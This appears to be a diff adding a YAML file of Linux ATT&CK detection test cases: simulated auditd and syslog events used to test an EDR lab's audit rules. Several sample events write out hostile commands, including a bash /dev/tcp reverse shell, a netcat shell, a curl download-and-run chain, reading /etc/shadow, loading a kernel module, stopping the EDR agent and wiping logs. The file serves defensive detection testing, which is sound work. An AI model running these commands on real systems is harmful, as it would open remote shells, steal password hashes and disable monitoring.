@@ -1,0 +1,139 @@
+# Linux ATT&CK detection cases: the audit records configs/auditd/edr.rules produces (key = the rule's -k),
+# and the syslog lines the system writes. lab/tests/attack.py lays audit records out as auditd does,
+# hex-encoding arguments that contain spaces, so rules are tested against what really arrives.
+#
+#   linux.audit: {key, exe, argv, syscall, path, uid}   or   linux.log: syslog message (after the host name)
+
+- id: lin-reverse-shell
+  technique: T1059.004
+  tactic: execution
+  title: Interactive shell redirected to a network socket (reverse shell)
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/bash, argv: [bash, -c, "bash -i >& /dev/tcp/198.51.100.7/4444 0>&1"]}
+
+- id: lin-netcat-exec
+  technique: T1059.004
+  tactic: execution
+  title: netcat runs a shell for a remote peer
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/nc.traditional, comm: nc, argv: [nc, -e, /bin/sh, 198.51.100.7, "4444"]}
+
+- id: lin-exec-from-shm
+  technique: T1204.002
+  tactic: execution
+  title: Program runs from /dev/shm or /tmp
+  linux:
+    audit: {key: edr_exec, exe: /dev/shm/.x, comm: .x, argv: [/dev/shm/.x, -d]}
+
+- id: lin-download-to-tmp
+  technique: T1105
+  tactic: command-and-control
+  title: File downloaded into /tmp and made executable in one command
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/bash, argv: [sh, -c, "curl -fsSL http://198.51.100.7/k -o /tmp/k && chmod +x /tmp/k && /tmp/k"]}
+
+- id: lin-authorized-keys
+  technique: T1098.004
+  tactic: persistence
+  title: SSH authorized_keys changed
+  linux:
+    audit: {key: edr_persist, exe: /usr/bin/bash, syscall: openat, path: /root/.ssh/authorized_keys}
+
+- id: lin-cron-file
+  technique: T1053.003
+  tactic: persistence
+  title: File written in /etc/cron.d
+  linux:
+    audit: {key: edr_persist, exe: /usr/bin/tee, syscall: openat, path: /etc/cron.d/sysupdate, nametype: CREATE}
+
+- id: lin-systemd-unit
+  technique: T1543.002
+  tactic: persistence
+  title: systemd unit file written
+  linux:
+    audit: {key: edr_persist, exe: /usr/bin/cp, syscall: openat, path: /etc/systemd/system/dbus-helper.service, nametype: CREATE}
+
+- id: lin-useradd
+  technique: T1136.001
+  tactic: persistence
+  title: Local user created
+  linux:
+    log: "useradd[2201]: new user: name=svc-backup, UID=1002, GID=1002, home=/home/svc-backup, shell=/bin/bash, from=/dev/pts/0"
+
+- id: lin-passwd-written
+  technique: T1136.001
+  tactic: persistence
+  title: /etc/passwd written outside the account tools
+  linux:
+    audit: {key: edr_identity, exe: /usr/bin/python3.12, comm: python3, syscall: openat, path: /etc/passwd}
+
+- id: lin-sudoers
+  technique: T1548.003
+  tactic: privilege-escalation
+  title: sudoers changed
+  linux:
+    audit: {key: edr_priv, exe: /usr/bin/bash, syscall: openat, path: /etc/sudoers.d/90-local}
+
+- id: lin-setuid
+  technique: T1548.001
+  tactic: privilege-escalation
+  title: setuid bit set on a file
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/chmod, argv: [chmod, u+s, /tmp/.rootsh]}
+
+- id: lin-shadow-read
+  technique: T1003.008
+  tactic: credential-access
+  title: Password hashes read from /etc/shadow
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/cat, argv: [cat, /etc/shadow]}
+
+- id: lin-ssh-brute-force
+  technique: T1110.001
+  tactic: credential-access
+  title: SSH password guessing
+  linux:
+    repeat: 10
+    log: "sshd[3112]: Failed password for root from 198.51.100.7 port 51544 ssh2"
+
+- id: lin-kernel-module
+  technique: T1547.006
+  tactic: persistence
+  title: Kernel module loaded
+  linux:
+    audit: {key: edr_modules, exe: /usr/sbin/kmod, comm: insmod, syscall: finit_module, argv: [insmod, /tmp/rk.ko]}
+
+- id: lin-ptrace
+  technique: T1055.008
+  tactic: defense-evasion
+  title: Process attached to another with ptrace
+  linux:
+    audit: {key: edr_ptrace, exe: /tmp/inject, comm: inject, syscall: ptrace}
+
+- id: lin-edr-config-tamper
+  technique: T1562.001
+  tactic: defense-evasion
+  title: EDR agent configuration changed
+  linux:
+    audit: {key: edr_tamper, exe: /usr/bin/bash, syscall: openat, path: /var/ossec/etc/ossec.conf}
+
+- id: lin-edr-stopped
+  technique: T1562.001
+  tactic: defense-evasion
+  title: EDR agent service stopped
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/systemctl, argv: [systemctl, stop, wazuh-agent]}
+
+- id: lin-log-wiped
+  technique: T1070.002
+  tactic: defense-evasion
+  title: System log emptied
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/truncate, argv: [truncate, -s, "0", /var/log/auth.log]}
+
+- id: lin-history-off
+  technique: T1070.003
+  tactic: defense-evasion
+  title: Shell history removed
+  linux:
+    audit: {key: edr_exec, exe: /usr/bin/rm, argv: [rm, -f, /root/.bash_history]}
